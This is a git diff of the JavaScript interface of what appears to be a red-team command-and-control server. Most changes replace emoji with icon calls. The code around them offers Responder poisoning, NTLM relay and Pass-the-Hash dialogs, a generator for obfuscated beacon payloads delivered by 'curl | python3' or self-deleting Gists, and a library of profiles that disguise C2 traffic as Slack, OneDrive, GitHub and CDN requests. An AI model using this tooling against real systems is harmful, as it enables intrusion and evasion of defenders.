+  panel.innerHTML = '<h2>'+ico("display")+' Remote Desktop / VNC</h2>'
+    +'<button class="loot-close" onclick="this.closest(\'.loot-overlay\').remove()">'+ico("close")+'</button>'
     +'<p style="font-size:11px;color:var(--text2);margin:0 0 12px">Launches xfreerdp or VNC viewer on the Teamserver. Supports Pass-the-Hash via xfreerdp /pth flag.</p>'
     +'<div class="avenum-form">'
     +'<label>Mode <select id="rdp-mode" style="padding:6px 8px;background:var(--bg2);color:var(--text);border:1px solid var(--border);border-radius:4px;font-size:12px">'
@@ -7023,7 +7511,7 @@ function showRdpDialog(){
     +'<label class="ave-check"><input type="checkbox" id="rdp-hash"> Pass-the-Hash (NTLM)</label>'
     +'<label class="ave-check"><input type="checkbox" id="rdp-fullscreen"> Fullscreen</label>'
     +'<label class="ave-check"><input type="checkbox" id="rdp-cert" checked> Ignore certificate warnings</label>'
-    +'<button class="ave-run" onclick="launchRdpSession()">&#128424; Connect</button>'
+    +'<button class="ave-run" onclick="launchRdpSession()">'+ico("display")+' Connect</button>'
     +'</div>';
   overlay.appendChild(panel);
   document.body.appendChild(overlay);
@@ -7062,8 +7550,8 @@ function showRelayKingDialog(){
   const panel = document.createElement("div");
   panel.className = "loot-panel";
   panel.style.minWidth = "420px";
-  panel.innerHTML = '<h2>👑 RelayKing — NTLM Relay Audit</h2>'
-    +'<button class="loot-close" onclick="this.closest(\'.loot-overlay\').remove()">✕</button>'
+  panel.innerHTML = '<h2>'+ico("crown")+' RelayKing — NTLM Relay Audit</h2>'
+    +'<button class="loot-close" onclick="this.closest(\'.loot-overlay\').remove()">'+ico("close")+'</button>'
     +'<p style="font-size:11px;color:var(--text2);margin:0 0 12px">Scans for NTLM relay opportunities across SMB, LDAP, HTTP, MSSQL. Identifies signing, EPA, channel binding, Ghost SPNs, NTLMv1.</p>'
     +'<div class="avenum-form">'
     +'<label>Target(s) <input id="rk-target" placeholder="10.0.0.0/24, hostname, or IP range"></label>'
@@ -7092,7 +7580,7 @@ function showRelayKingDialog(){
     +'</div>'
     +'<label>Threads <input id="rk-threads" value="10" style="width:60px"></label>'
     +'<label>Extra args <input id="rk-extra" placeholder="e.g. -vv --no-ghosts"></label>'
-    +'<button class="ave-run" onclick="runRelayKing()">👑 Run RelayKing</button>'
+    +'<button class="ave-run" onclick="runRelayKing()">'+ico("crown")+' Run RelayKing</button>'
     +'</div>';
   overlay.appendChild(panel);
   document.body.appendChild(overlay);
@@ -7155,8 +7643,8 @@ function showResponderDialog(){
   const panel = document.createElement("div");
   panel.className = "loot-panel";
   panel.style.minWidth = "400px";
-  panel.innerHTML = '<h2>📡 Responder — LLMNR/NBT-NS/mDNS Poisoner</h2>'
-    +'<button class="loot-close" onclick="this.closest(\'.loot-overlay\').remove()">✕</button>'
+  panel.innerHTML = '<h2>'+ico("antenna")+' Responder — LLMNR/NBT-NS/mDNS Poisoner</h2>'
+    +'<button class="loot-close" onclick="this.closest(\'.loot-overlay\').remove()">'+ico("close")+'</button>'
     +'<p style="font-size:11px;color:var(--text2);margin:0 0 12px">Poisons LLMNR, NBT-NS, and mDNS to capture Net-NTLM hashes. Use Analyze mode (-A) first to observe traffic without poisoning.</p>'
     +'<div class="avenum-form">'
     +'<label>Interface <input id="rsp-iface" placeholder="eth0" value="eth0"></label>'
@@ -7172,8 +7660,8 @@ function showResponderDialog(){
     +'<label class="ave-check"><input type="checkbox" id="rsp-verbose"> Verbose (-v)</label>'
     +'</div>'
     +'<label>Extra args <input id="rsp-extra" placeholder="e.g. --lm --disable-ess"></label>'
-    +'<button class="ave-run" onclick="runResponder()">📡 Start Responder</button>'
-    +'<div class="nxc-note" style="margin-top:8px">⚠ Poison mode will actively intercept network traffic. Use Analyze first. Requires host networking (--net=host).</div>'
+    +'<button class="ave-run" onclick="runResponder()">'+ico("antenna")+' Start Responder</button>'
+    +'<div class="nxc-note" style="margin-top:8px">'+ico("warn")+' Poison mode will actively intercept network traffic. Use Analyze first. Requires host networking (--net=host).</div>'
     +'</div>';
   overlay.appendChild(panel);
   document.body.appendChild(overlay);
@@ -7231,8 +7719,8 @@ async function showBeaconGen(){
   panel.className = "loot-panel";
   panel.style.minWidth = "480px";
   panel.style.maxWidth = "600px";
-  panel.innerHTML = '<h2>\u{1F680} Beacon Generator</h2>'
-    +'<button class="loot-close" onclick="this.closest(\'.loot-overlay\').remove()">✕</button>'
+  panel.innerHTML = '<h2>'+ico("rocket")+' Beacon Generator</h2>'
+    +'<button class="loot-close" onclick="this.closest(\'.loot-overlay\').remove()">'+ico("close")+'</button>'
     +'<p style="font-size:11px;color:var(--text2);margin:0 0 12px">Generate an obfuscated Python beacon payload. Multiple compression and encoding layers make static detection harder.</p>'
     +'<div class="avenum-form">'
     +'<div class="nxc-section" style="padding:8px 0 4px">Transport Protocols</div>'
@@ -7244,7 +7732,7 @@ async function showBeaconGen(){
     +'</div>'
     +'<div id="bg-proto-https-opts" class="bgen-proto-opts">'
     +'<label>C2 Callback URL <input id="bg-url" value="'+esc(defaultUrl)+'" placeholder="https://c2.example.com:8443/api/v1/beacon"></label>'
-    +(defaultUrl ? '' : '<p id="bg-url-note" style="font-size:10px;color:var(--yellow);margin:2px 0 6px">&#9888; Not prefilled: this page is open on loopback, e.g. through an SSH tunnel, so it cannot tell which address beacons can reach. Enter the C2 host as the targets see it, port '+esc(String(cfg.port))+'.</p>')
+    +(defaultUrl ? '' : '<p id="bg-url-note" style="font-size:10px;color:var(--yellow);margin:2px 0 6px">'+ico("warn")+' Not prefilled: this page is open on loopback, e.g. through an SSH tunnel, so it cannot tell which address beacons can reach. Enter the C2 host as the targets see it, port '+esc(String(cfg.port))+'.</p>')
     +'</div>'
     +'<div id="bg-proto-dns-opts" class="bgen-proto-opts" style="display:none">'
     +'<label>DNS Domain <input id="bg-dns-domain" placeholder="c2.example.com"></label>'
@@ -7303,46 +7791,46 @@ async function showBeaconGen(){
     +'</div>'
     +'<label>Keepalive (sec) <input id="bg-tunnel-keepalive" type="number" placeholder="empty = the endpoint default"></label>'
     +'<label class="ave-check" style="margin-top:4px"><input type="checkbox" id="bg-tunnel-slow"> Allow slow crypto</label>'
-    +'<p style="font-size:10px;color:var(--yellow);margin:2px 0 6px">&#9888; A host with no libcrypto runs AES-256-GCM in pure Python at roughly 50-200 KB/s. Without this the endpoint refuses to start there; with it the tunnel runs, slowly, and every session reads like a slow network.</p>'
+    +'<p style="font-size:10px;color:var(--yellow);margin:2px 0 6px">'+ico("warn")+' A host with no libcrypto runs AES-256-GCM in pure Python at roughly 50-200 KB/s. Without this the endpoint refuses to start there; with it the tunnel runs, slowly, and every session reads like a slow network.</p>'
     +'</div>'
     +'<div class="nxc-section" style="padding:8px 0 4px">Delivery Method</div>'
     +'<div class="bgen-delivery">'
     +'<label class="bgen-dlabel"><input type="radio" name="bg-delivery" value="inline" checked> <span>Inline one-liner</span></label>'
-    +'<label class="bgen-dlabel'+(ghOk?'':' disabled')+'"><input type="radio" name="bg-delivery" value="gist"'+(ghOk?'':' disabled')+'> <span>GitHub Gist'+(ghOk?' ✔':' (gh CLI not available)')+'</span></label>'
+    +'<label class="bgen-dlabel'+(ghOk?'':' disabled')+'"><input type="radio" name="bg-delivery" value="gist"'+(ghOk?'':' disabled')+'> <span>GitHub Gist'+(ghOk?' '+ico("check"):' (gh CLI not available)')+'</span></label>'
     +'</div>'
     +'<div id="bg-gist-opts" style="display:none">'
     +'<label>Gist filename <input id="bg-gist-fn" value="update.py" placeholder="update.py"></label>'
     +'<p style="font-size:10px;color:var(--text2);margin:2px 0 0">Creates a private gist. Auto-deletes when an agent connects.</p>'
     +'</div>'
     +'<div style="display:flex;gap:8px;align-items:center">'
-    +'<button class="ave-run" style="flex:1" onclick="runBeaconGen()">\u{1F680} Generate Payload</button>'
-    +'<button class="c2pe-profile-btn" style="padding:6px 12px;border-radius:4px;cursor:pointer;font-size:11px;border:1px solid;background:none;font-family:inherit" onclick="showC2ProfileEditor()">&#128737; C2 Profile</button>'
+    +'<button class="ave-run" style="flex:1" onclick="runBeaconGen()">'+ico("rocket")+' Generate Payload</button>'
+    +'<button class="c2pe-profile-btn" style="padding:6px 12px;border-radius:4px;cursor:pointer;font-size:11px;border:1px solid;background:none;font-family:inherit" onclick="showC2ProfileEditor()">'+ico("shield")+' C2 Profile</button>'
     +'<span id="bg-profile-status" style="font-size:9px;color:var(--text2)"></span>'
     +'</div>'
     +'<div id="bg-result"></div>'
-    +'<button class="bgen-flow-toggle" onclick="this.classList.toggle(\'open\')"><span class="chevron">&#9654;</span> Pipeline Flow</button>'
+    +'<button class="bgen-flow-toggle" onclick="this.classList.toggle(\'open\')"><span class="chevron">'+ico("chevron")+'</span> Pipeline Flow</button>'
     +'<div class="bgen-flow-wrap"><div class="bflow">'
-    +'<div class="bflow-node active"><span class="bflow-icon">\u{1F680}</span><div class="bflow-body"><div class="bflow-title">Beacon Generator</div><div class="bflow-desc">Configure URL, key, interval, jitter, obfuscation layers</div></div></div>'
+    +'<div class="bflow-node active"><span class="bflow-icon">'+ico('rocket')+'</span><div class="bflow-body"><div class="bflow-title">Beacon Generator</div><div class="bflow-desc">Configure URL, key, interval, jitter, obfuscation layers</div></div></div>'
     +'<div class="bflow-arrow"><div class="bflow-arrow-line"></div><svg width="8" height="6"><path d="M4 6L0 0h8z" fill="currentColor" opacity="0.3"/></svg></div>'
-    +'<div class="bflow-node profile" onclick="showC2ProfileEditor()"><span class="bflow-icon">\u{1F6E1}</span><div class="bflow-body"><div class="bflow-title">C2 Profile Editor</div><div class="bflow-desc">Syntax highlighting, tutorial, linter — click to open</div></div></div>'
+    +'<div class="bflow-node profile" onclick="showC2ProfileEditor()"><span class="bflow-icon">'+ico('shield')+'</span><div class="bflow-body"><div class="bflow-title">C2 Profile Editor</div><div class="bflow-desc">Syntax highlighting, tutorial, linter — click to open</div></div></div>'
     +'<div class="bflow-arrow"><div class="bflow-arrow-line"></div><svg width="8" height="6"><path d="M4 6L0 0h8z" fill="currentColor" opacity="0.3"/></svg></div>'
     +'<div class="bflow-or"><div class="bflow-or-line"></div><span class="bflow-or-badge">3 input paths</span><div class="bflow-or-line"></div></div>'
     +'<div class="bflow-arrow"><svg width="8" height="6"><path d="M4 6L0 0h8z" fill="currentColor" opacity="0.3"/></svg></div>'
     +'<div class="bflow-split">'
-    +'<div class="bflow-node"><span class="bflow-icon">\u{1F4C4}</span><div class="bflow-body"><div class="bflow-title">Template</div><div class="bflow-desc">Azure/CDN preset</div></div></div>'
-    +'<div class="bflow-node burp" onclick="showC2ProfileEditor();setTimeout(showBurpImport,300)"><span class="bflow-icon">\u{1F50D}</span><div class="bflow-body"><div class="bflow-title">Burp Import</div><div class="bflow-desc">Paste raw HTTP</div></div></div>'
-    +'<div class="bflow-node"><span class="bflow-icon">\u{270F}</span><div class="bflow-body"><div class="bflow-title">Manual</div><div class="bflow-desc">Write profile</div></div></div>'
+    +'<div class="bflow-node"><span class="bflow-icon">'+ico('doc')+'</span><div class="bflow-body"><div class="bflow-title">Template</div><div class="bflow-desc">Azure/CDN preset</div></div></div>'
+    +'<div class="bflow-node burp" onclick="showC2ProfileEditor();setTimeout(showBurpImport,300)"><span class="bflow-icon">'+ico('search')+'</span><div class="bflow-body"><div class="bflow-title">Burp Import</div><div class="bflow-desc">Paste raw HTTP</div></div></div>'
+    +'<div class="bflow-node"><span class="bflow-icon">'+ico('pencil')+'</span><div class="bflow-body"><div class="bflow-title">Manual</div><div class="bflow-desc">Write profile</div></div></div>'
     +'</div>'
     +'<div class="bflow-arrow"><div class="bflow-arrow-line"></div><svg width="8" height="6"><path d="M4 6L0 0h8z" fill="currentColor" opacity="0.3"/></svg></div>'
-    +'<div class="bflow-node lint"><span class="bflow-icon">\u{26A1}</span><div class="bflow-body"><div class="bflow-title">Lint &amp; Validate</div><div class="bflow-desc">Syntax, braces, transforms, required fields</div></div></div>'
+    +'<div class="bflow-node lint"><span class="bflow-icon">'+ico('bolt')+'</span><div class="bflow-body"><div class="bflow-title">Lint &amp; Validate</div><div class="bflow-desc">Syntax, braces, transforms, required fields</div></div></div>'
     +'<div class="bflow-arrow"><div class="bflow-arrow-line"></div><svg width="8" height="6"><path d="M4 6L0 0h8z" fill="currentColor" opacity="0.3"/></svg></div>'
-    +'<div class="bflow-node gen"><span class="bflow-icon">\u{1F3AF}</span><div class="bflow-body"><div class="bflow-title">Generate Payload</div><div class="bflow-desc">Multi-layer obfuscation → inline or GitHub Gist</div></div></div>'
+    +'<div class="bflow-node gen"><span class="bflow-icon">'+ico('target')+'</span><div class="bflow-body"><div class="bflow-title">Generate Payload</div><div class="bflow-desc">Multi-layer obfuscation → inline or GitHub Gist</div></div></div>'
     +'<div class="bflow-arrow"><div class="bflow-arrow-line"></div><svg width="8" height="6"><path d="M4 6L0 0h8z" fill="currentColor" opacity="0.3"/></svg></div>'
     +'<div class="bflow-or"><div class="bflow-or-line"></div><span class="bflow-or-badge">delivery</span><div class="bflow-or-line"></div></div>'
     +'<div class="bflow-arrow"><svg width="8" height="6"><path d="M4 6L0 0h8z" fill="currentColor" opacity="0.3"/></svg></div>'
     +'<div class="bflow-split">'
-    +'<div class="bflow-node gen"><span class="bflow-icon">\u{1F4CB}</span><div class="bflow-body"><div class="bflow-title">Inline</div><div class="bflow-desc">curl | python3</div></div></div>'
-    +'<div class="bflow-node gen"><span class="bflow-icon">\u{1F517}</span><div class="bflow-body"><div class="bflow-title">GitHub Gist</div><div class="bflow-desc">Private, auto-delete</div></div></div>'
+    +'<div class="bflow-node gen"><span class="bflow-icon">'+ico('clipboard')+'</span><div class="bflow-body"><div class="bflow-title">Inline</div><div class="bflow-desc">curl | python3</div></div></div>'
+    +'<div class="bflow-node gen"><span class="bflow-icon">'+ico('link')+'</span><div class="bflow-body"><div class="bflow-title">GitHub Gist</div><div class="bflow-desc">Private, auto-delete</div></div></div>'
     +'</div>'
     +'</div></div>'
     +'</div>';
@@ -7360,7 +7848,7 @@ async function showBeaconGen(){
       const cfg = d.config || {};
       const nGet = (cfg.http_get?.uris||[]).length;
       const nPost = (cfg.http_post?.uris||[]).length;
-      el.innerHTML = '<span style="color:var(--green)">✔ Profile active</span>';
+      el.innerHTML = '<span style="color:var(--green)">'+ico("check")+' Profile active</span>';
       if(nGet||nPost) el.innerHTML += ` (${nGet+nPost} URIs)`;
     } else {
       el.textContent = "No profile — using default evasion";
@@ -7379,7 +7867,7 @@ function bgProtoChanged(){
   });
   const note = document.getElementById("bg-proto-note");
   if(note){
-    if(active.length===0) note.textContent = "⚠ Select at least one transport protocol";
+    if(active.length===0) note.innerHTML = ico("warn")+" Select at least one transport protocol";
     else if(active.length===1) note.textContent = "Channel: "+active[0];
     else note.textContent = "Primary: "+active[0]+" · Fallback: "+active.slice(1).join(" → ");
   }
@@ -7536,17 +8024,17 @@ async function runBeaconGen(){
       +'<div class="bgen-tab-bar">'
       +'<button class="bgen-tab active" onclick="bgenTab(this,\'unix\')">Linux / macOS</button>'
       +'<button class="bgen-tab" onclick="bgenTab(this,\'win\')">Windows</button>'
-      +'<button class="bgen-tab" onclick="bgenTab(this,\'deob\')">\u{1F50D} Deobfuscate</button>'
+      +'<button class="bgen-tab" onclick="bgenTab(this,\'deob\')">'+ico("search")+' Deobfuscate</button>'
       +'</div>'
       +'<div class="bgen-code" id="bg-code">'+esc(data.oneliner_unix)+'</div>'
       +'<div id="bg-deob" style="display:none"></div>'
       +'<div class="bgen-meta" id="bg-meta">'
-      +'<span>\u{1F510} '+data.layers+' obfuscation layers</span>'
-      +'<span>\u{1F4E6} '+Math.round(data.size/1024)+' KB payload</span>'
-      +'<span>\u{1F4C4} '+Math.round(data.raw_size/1024)+' KB source</span>'
+      +'<span>'+ico("lock")+' '+data.layers+' obfuscation layers</span>'
+      +'<span>'+ico("archive")+' '+Math.round(data.size/1024)+' KB payload</span>'
+      +'<span>'+ico("doc")+' '+Math.round(data.raw_size/1024)+' KB source</span>'
       +'</div>'
       +(tunId ? '<div style="font-size:10px;color:var(--text2);padding:4px 0">Tunnel identity <code>'+tunId+'</code> &middot; the key of the SOCKS and shell port tables in the Tunnel panel, and what you delete from the key store to retire this build</div>' : '')
-      +'<button class="bgen-copy" onclick="bgenCopy()">\u{1F4CB} Copy to Clipboard</button>'
+      +'<button class="bgen-copy" onclick="bgenCopy()">'+ico("clipboard")+' Copy to Clipboard</button>'
       +'</div>';
     container._unix = data.oneliner_unix;
     container._win = data.oneliner_win;
@@ -7555,7 +8043,7 @@ async function runBeaconGen(){
   }catch(e){
     toast("err","Beacon Gen","Generation failed: "+e.message,4000);
   }finally{
-    if(btn){ btn.disabled=false; btn.textContent="\u{1F680} Generate Payload"; }
+    if(btn){ btn.disabled=false; btn.innerHTML=ico("rocket")+" Generate Payload"; }
   }
 }
 
@@ -7593,13 +8081,13 @@ async function runBeaconGist(){
       +'</div>'
       +'<div class="bgen-code" id="bg-code">'+esc(data.oneliner_unix)+'</div>'
       +'<div class="bgen-meta" id="bg-meta">'
-      +'<span>\u{1F510} '+data.layers+' layers</span>'
-      +'<span>\u{1F4E6} '+Math.round(data.size/1024)+' KB</span>'
-      +'<span style="color:var(--green)">\u{2702}️ auto-delete on connect</span>'
+      +'<span>'+ico("lock")+' '+data.layers+' layers</span>'
+      +'<span>'+ico("archive")+' '+Math.round(data.size/1024)+' KB</span>'
+      +'<span style="color:var(--green)">'+ico("scissors")+' auto-delete on connect</span>'
       +'</div>'
       +'<div style="display:flex;gap:6px;align-self:flex-end">'
-      +'<button class="bgen-copy" onclick="bgenCopy()">\u{1F4CB} Copy</button>'
-      +'<button class="bgen-copy" style="color:var(--orange);border-color:rgba(255,170,0,0.3)" onclick="bgenDeleteGist(\''+data.gist_id+'\')">\u{1F5D1}️ Delete Gist</button>'
+      +'<button class="bgen-copy" onclick="bgenCopy()">'+ico("clipboard")+' Copy</button>'
+      +'<button class="bgen-copy" style="color:var(--orange);border-color:rgba(255,170,0,0.3)" onclick="bgenDeleteGist(\''+data.gist_id+'\')">'+ico("trash")+' Delete Gist</button>'
       +'</div>'
       +'<div style="font-size:10px;color:var(--text2);padding:4px 0">Gist: <a href="'+esc(data.gist_url)+'" target="_blank" style="color:var(--blue)">'+esc(data.gist_id)+'</a> &middot; File: '+esc(data.filename)+'</div>'
       +(tunId ? '<div style="font-size:10px;color:var(--text2);padding:4px 0">Tunnel identity <code>'+tunId+'</code> &middot; the key of the SOCKS and shell port tables in the Tunnel panel, and what you delete from the key store to retire this build</div>' : '')
@@ -7611,7 +8099,7 @@ async function runBeaconGist(){
   }catch(e){
     toast("err","Beacon Gist","Failed: "+e.message,4000);
   }finally{
-    if(btn){ btn.disabled=false; btn.textContent="\u{1F680} Generate Payload"; }
+    if(btn){ btn.disabled=false; btn.innerHTML=ico("rocket")+" Generate Payload"; }
   }
 }
 
@@ -7654,7 +8142,7 @@ function bgenTab(el, platform){
           +'<span class="bgen-deob-badge">'+(isRaw?'Original':'Layer '+l.layer)+'</span>'
           +'<div class="bgen-deob-right">'
           +'<span class="bgen-deob-size">'+Math.round(l.size/1024)+' KB</span>'
-          +'<span class="bgen-deob-chevron">&#9654;</span>'
+          +'<span class="bgen-deob-chevron">'+ico("chevron")+'</span>'
           +'</div></div>'
           +'<div class="bgen-deob-body">'
           +'<div class="bgen-deob-desc">'+desc+'</div>'
@@ -7829,7 +8317,7 @@ function showC2ProfileEditor(){
 
   const tutorial = `
 <div class="c2pe-tut-section open">
-  <div class="c2pe-tut-hdr" onclick="c2peTutToggle(this)">Overview <span class="chevron">&#9654;</span></div>
+  <div class="c2pe-tut-hdr" onclick="c2peTutToggle(this)">Overview <span class="chevron">${ico('chevron')}</span></div>
   <div class="c2pe-tut-body">
     <p>A <b>Malleable C2 Profile</b> defines how beacon traffic looks on the wire. It controls HTTP headers, URIs, encoding, and timing to make C2 traffic blend in with legitimate services.</p>
     <h4>Basic Syntax</h4>
@@ -7845,7 +8333,7 @@ http-get {               # Block definitions
   </div>
 </div>
 <div class="c2pe-tut-section">
-  <div class="c2pe-tut-hdr" onclick="c2peTutToggle(this)">Global Options <span class="chevron">&#9654;</span></div>
+  <div class="c2pe-tut-hdr" onclick="c2peTutToggle(this)">Global Options <span class="chevron">${ico('chevron')}</span></div>
   <div class="c2pe-tut-body">
     <table>
       <tr><th>Option</th><th>Description</th></tr>
@@ -7861,7 +8349,7 @@ http-get {               # Block definitions
   </div>
 </div>
 <div class="c2pe-tut-section">
-  <div class="c2pe-tut-hdr" onclick="c2peTutToggle(this)">http-get / http-post <span class="chevron">&#9654;</span></div>
+  <div class="c2pe-tut-hdr" onclick="c2peTutToggle(this)">http-get / http-post <span class="chevron">${ico('chevron')}</span></div>
   <div class="c2pe-tut-body">
     <p>Define how beacon check-in (GET) and output submission (POST) look.</p>
     <pre>http-get {
@@ -7889,7 +8377,7 @@ http-get {               # Block definitions
   </div>
 </div>
 <div class="c2pe-tut-section">
-  <div class="c2pe-tut-hdr" onclick="c2peTutToggle(this)">Data Transforms <span class="chevron">&#9654;</span></div>
+  <div class="c2pe-tut-hdr" onclick="c2peTutToggle(this)">Data Transforms <span class="chevron">${ico('chevron')}</span></div>
   <div class="c2pe-tut-body">
     <p>Transform blocks encode data for transport. Applied top-to-bottom.</p>
     <table>
@@ -7913,7 +8401,7 @@ http-get {               # Block definitions
   </div>
 </div>
 <div class="c2pe-tut-section">
-  <div class="c2pe-tut-hdr" onclick="c2peTutToggle(this)">https-certificate <span class="chevron">&#9654;</span></div>
+  <div class="c2pe-tut-hdr" onclick="c2peTutToggle(this)">https-certificate <span class="chevron">${ico('chevron')}</span></div>
   <div class="c2pe-tut-body">
     <p>Configure the TLS certificate for HTTPS listeners.</p>
     <pre>https-certificate {
@@ -7926,7 +8414,7 @@ http-get {               # Block definitions
   </div>
 </div>
 <div class="c2pe-tut-section">
-  <div class="c2pe-tut-hdr" onclick="c2peTutToggle(this)">stage / process-inject / post-ex <span class="chevron">&#9654;</span></div>
+  <div class="c2pe-tut-hdr" onclick="c2peTutToggle(this)">stage / process-inject / post-ex <span class="chevron">${ico('chevron')}</span></div>
   <div class="c2pe-tut-body">
     <h4>stage { }</h4>
     <p>Controls Beacon DLL loading. Key options: <code>allocator</code>, <code>cleanup</code>, <code>obfuscate</code>, <code>sleep_mask</code>, <code>stomppe</code>, <code>userwx</code>, <code>smartinject</code>.</p>
@@ -7946,7 +8434,7 @@ http-get {               # Block definitions
   </div>
 </div>
 <div class="c2pe-tut-section">
-  <div class="c2pe-tut-hdr" onclick="c2peTutToggle(this)">Example Profiles <span class="chevron">&#9654;</span></div>
+  <div class="c2pe-tut-hdr" onclick="c2peTutToggle(this)">Example Profiles <span class="chevron">${ico('chevron')}</span></div>
   <div class="c2pe-tut-body">
     <p>Community profiles that mimic real services:</p>
     <table>
@@ -7958,22 +8446,22 @@ http-get {               # Block definitions
       <tr><td>jquery-c2.4.2</td><td>jQuery CDN requests</td></tr>
       <tr><td>safebrowsing</td><td>Google Safe Browsing</td></tr>
     </table>
-    <p style="margin-top:8px"><a href="https://github.com/BC-SECURITY/Malleable-C2-Profiles" target="_blank" style="color:var(--blue)">Browse community profiles on GitHub &#8599;</a></p>
+    <p style="margin-top:8px"><a href="https://github.com/BC-SECURITY/Malleable-C2-Profiles" target="_blank" style="color:var(--blue)">Browse community profiles on GitHub ${ico('external')}</a></p>
   </div>
 </div>`;
 
   overlay.innerHTML = `
 <div class="c2pe-panel">
-  <button class="c2pe-close" onclick="_c2ProfileSource=this.closest('.c2pe-panel').querySelector('textarea').value;this.closest('.c2pe-overlay').remove()">&#10005;</button>
+  <button class="c2pe-close" onclick="_c2ProfileSource=this.closest('.c2pe-panel').querySelector('textarea').value;this.closest('.c2pe-overlay').remove()">${ico('close')}</button>
   <div class="c2pe-topbar">
-    <h2>&#128737; Malleable C2 Profile Editor</h2>
-    <button class="c2pe-lint-btn" onclick="c2peLint()">&#9889; Lint</button>
-    <button onclick="c2peSaveProfile()" style="border-color:rgba(77,170,87,0.5);color:var(--green)">&#128190; Save &amp; Apply</button>
-    <button onclick="c2pePushProfile()" style="border-color:rgba(255,26,26,0.4);color:var(--red)">&#128225; Push to Agents</button>
-    <button onclick="showBurpImport()">&#128270; Import from Burp</button>
-    <button onclick="showC2Library()">&#128218; Library</button>
-    <button onclick="c2peLoadDefault()">&#128196; Template</button>
-    <button onclick="c2peClear()">&#128465; Clear</button>
+    <h2>${ico('shield')} Malleable C2 Profile Editor</h2>
+    <button class="c2pe-lint-btn" onclick="c2peLint()">${ico('bolt')} Lint</button>
+    <button onclick="c2peSaveProfile()" style="border-color:rgba(77,170,87,0.5);color:var(--green)">${ico('save')} Save &amp; Apply</button>
+    <button onclick="c2pePushProfile()" style="border-color:rgba(255,26,26,0.4);color:var(--red)">${ico('antenna')} Push to Agents</button>
+    <button onclick="showBurpImport()">${ico('search')} Import from Burp</button>
+    <button onclick="showC2Library()">${ico('books')} Library</button>
+    <button onclick="c2peLoadDefault()">${ico('doc')} Template</button>
+    <button onclick="c2peClear()">${ico('trash')} Clear</button>
   </div>
   <div class="c2pe-body">
     <div class="c2pe-editor-wrap">
@@ -8093,7 +8581,7 @@ async function c2peLint(){
     });
     const all = [...(data.errors||[]),...(data.warnings||[]),...(data.info||[])];
     if(all.length === 0){
-      bar.innerHTML = '<div class="c2pe-lint-summary" style="color:var(--green)">&#10003; Profile is valid — no issues found ('+data.line_count+' lines)</div>';
+      bar.innerHTML = '<div class="c2pe-lint-summary" style="color:var(--green)">'+ico("check")+' Profile is valid — no issues found ('+data.line_count+' lines)</div>';
       toast("ok","C2 Profile","Profile is valid",3000);
       return;
     }
@@ -8140,7 +8628,7 @@ function c2peTutToggle(el){
 }
 
 const C2PE_LIBRARY = [
-{name:"Amazon CDN",icon:"\u{1F4E6}",desc:"Mimics Amazon CloudFront CDN traffic with typical e-commerce headers and cookie-based metadata.",tags:[["cdn","t-cdn"],["ecommerce","t-web"]],source:`# Amazon CloudFront CDN Profile
+{name:"Amazon CDN",icon:"archive",desc:"Mimics Amazon CloudFront CDN traffic with typical e-commerce headers and cookie-based metadata.",tags:[["cdn","t-cdn"],["ecommerce","t-web"]],source:`# Amazon CloudFront CDN Profile
 set sleeptime "45000";
 set jitter    "35";
 set useragent "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/125.0.0.0 Safari/537.36";
@@ -8214,7 +8702,7 @@ http-post {
     }
 }
 `},
-{name:"Slack Webhook",icon:"\u{1F4AC}",desc:"Emulates Slack API webhook and event subscription traffic patterns.",tags:[["saas","t-saas"],["api","t-api"]],source:`# Slack API Profile
+{name:"Slack Webhook",icon:"chat",desc:"Emulates Slack API webhook and event subscription traffic patterns.",tags:[["saas","t-saas"],["api","t-api"]],source:`# Slack API Profile
 set sleeptime "30000";
 set jitter    "40";
 set useragent "Slackbot 1.0 (+https://api.slack.com/robots)";
@@ -8287,7 +8775,7 @@ http-post {
     }
 }
 `},
-{name:"Google APIs",icon:"\u{1F50D}",desc:"Blends with Google Analytics and Fonts API traffic. Uses measurement protocol URIs.",tags:[["cdn","t-cdn"],["api","t-api"]],source:`# Google Analytics / APIs Profile
+{name:"Google APIs",icon:"search",desc:"Blends with Google Analytics and Fonts API traffic. Uses measurement protocol URIs.",tags:[["cdn","t-cdn"],["api","t-api"]],source:`# Google Analytics / APIs Profile
 set sleeptime "50000";
 set jitter    "25";
 set useragent "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/125.0.0.0 Safari/537.36";
@@ -8361,7 +8849,7 @@ http-post {
     }
 }
 `},
-{name:"OneDrive Sync",icon:"\u{2601}",desc:"Mimics Microsoft OneDrive file sync and delta API patterns with Azure certificate.",tags:[["saas","t-saas"],["cdn","t-cdn"]],source:`# Microsoft OneDrive Sync Profile
+{name:"OneDrive Sync",icon:"cloud",desc:"Mimics Microsoft OneDrive file sync and delta API patterns with Azure certificate.",tags:[["saas","t-saas"],["cdn","t-cdn"]],source:`# Microsoft OneDrive Sync Profile
 set sleeptime "55000";
 set jitter    "30";
 set useragent "Microsoft SkyDriveSync 24.125.0623.0001 ship; Windows NT 10.0 (22631)";
@@ -8435,7 +8923,7 @@ http-post {
     }
 }
 `},
-{name:"jQuery CDN",icon:"\u{1F4DC}",desc:"Classic CDN evasion profile disguised as jQuery and static asset requests. Widely used baseline.",tags:[["cdn","t-cdn"],["web","t-web"]],source:`# jQuery / Static Asset CDN Profile
+{name:"jQuery CDN",icon:"code",desc:"Classic CDN evasion profile disguised as jQuery and static asset requests. Widely used baseline.",tags:[["cdn","t-cdn"],["web","t-web"]],source:`# jQuery / Static Asset CDN Profile
 set sleeptime "60000";
 set jitter    "20";
 set useragent "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/125.0.0.0 Safari/537.36";
@@ -8502,7 +8990,7 @@ http-post {
     }
 }
 `},
-{name:"GitHub API",icon:"\u{1F419}",desc:"Disguises traffic as GitHub REST API calls for repository and gist operations.",tags:[["api","t-api"],["saas","t-saas"]],source:`# GitHub REST API Profile
+{name:"GitHub API",icon:"git",desc:"Disguises traffic as GitHub REST API calls for repository and gist operations.",tags:[["api","t-api"],["saas","t-saas"]],source:`# GitHub REST API Profile
 set sleeptime "40000";
 set jitter    "30";
 set useragent "GitHub-Hookshot/v1";
@@ -8577,7 +9065,7 @@ http-post {
     }
 }
 `},
-{name:"Outlook / O365",icon:"\u{1F4E7}",desc:"Emulates Microsoft Outlook Web and Exchange Online REST API traffic with OAuth tokens.",tags:[["saas","t-saas"],["api","t-api"]],source:`# Microsoft Outlook / Office 365 Profile
